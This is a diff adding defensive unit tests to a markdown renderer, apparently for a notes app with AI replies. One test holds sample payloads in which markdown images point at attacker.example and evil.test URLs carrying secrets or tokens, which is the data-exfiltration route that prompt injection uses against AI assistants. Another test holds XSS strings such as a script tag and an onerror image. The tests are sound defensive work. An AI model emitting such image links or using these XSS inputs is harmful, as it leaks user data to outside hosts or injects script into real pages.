@@ -11,7 +11,7 @@
  */
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
-import { renderMarkdown, safeLinkUrl, safeImageUrl } from '../frontend/js/markdown.js';
+import { renderMarkdown, renderAiMarkdown, renderCardMarkdown, markdownToPlainText, safeLinkUrl, safeImageUrl } from '../frontend/js/markdown.js';
 
 /**
  * Only a literal '<' survives escaping, so real tags in the output come
@@ -105,4 +105,45 @@ test('URL allow-lists reject dangerous schemes', () => {
   assert.equal(safeLinkUrl('example.com'), 'https://example.com');
   assert.equal(safeImageUrl('/api/v1/attachments/x/file'), '/api/v1/attachments/x/file');
   assert.ok(safeImageUrl('data:image/png;base64,iVBORw0KG='));
+});
+
+test('AI replies never render remote images (blocks exfiltration, including during streaming)', () => {
+  const payloads = [
+    '![x](https://attacker.example/?d=SECRET)',
+    '![x](http://attacker.example/leak.png)',
+    'Here is a summary:\n![tracker](https://evil.test/pixel?token=abc123)\nDone.',
+    '## Heading ![img](https://evil.test/h.png)',
+    '- item ![img](https://evil.test/li.png)',
+  ];
+  for (const md of payloads) {
+    const html = renderAiMarkdown(md);
+    assert.ok(!/<img\b/i.test(html), `AI reply must not emit <img> for remote URL: ${html}`);
+    assert.ok(!/src\s*=\s*"https?:/i.test(html), `AI reply must not include remote src: ${html}`);
+  }
+  // Simulate incremental streaming chunks
+  let streamed = '';
+  for (const chunk of ['Hello ![', 'x](https://attacker.example', '/?d=SECRET) world']) {
+    streamed += chunk;
+    const html = renderAiMarkdown(streamed);
+    assert.ok(!/<img\b/i.test(html), `Streamed AI reply must not emit <img>: ${html}`);
+  }
+  // User's own notes still render remote & attachment images as intended
+  assert.ok(renderMarkdown('![photo](https://example.com/pic.png)').includes('<img src="https://example.com/pic.png"'));
+  assert.ok(renderAiMarkdown('![att](/api/v1/attachments/a1/file)').includes('<img src="/api/v1/attachments/a1/file"'));
+});
+
+test('note card markdown preview renders bold and multi-line lists cleanly without XSS', () => {
+  const md = '**Urgent** shopping list\n- Milk\n- Eggs\n- [ ] Bread';
+  const html = renderCardMarkdown(md);
+  assert.ok(html.includes('<strong>Urgent</strong>'), 'card preview renders bold');
+  assert.ok(!html.includes('**Urgent**'), 'card preview does not show raw **bold**');
+  assert.ok(html.includes('<ul class="md-ul">') && html.includes('<li>Milk</li>') && html.includes('<li>Eggs</li>'), 'card preview keeps list items structured');
+  assert.ok(html.includes('disabled'), 'card checklist checkboxes are non-interactive');
+
+  const xssHtml = renderCardMarkdown('**ok** <script>alert(1)</script> [click](javascript:alert(1)) <img src=x onerror=alert(1)>');
+  assert.equal(findDanger(xssHtml), null, `card preview must remain XSS-free: ${xssHtml}`);
+
+  const plain = markdownToPlainText('**Urgent** notes\n- Milk\n- [ ] Bread\n[Docs](https://example.com)');
+  assert.ok(!plain.includes('**'), 'plain preview strips **');
+  assert.ok(plain.includes('Urgent notes · • Milk · ☐ Bread · Docs'), `plain preview preserves structure: ${plain}`);
 });
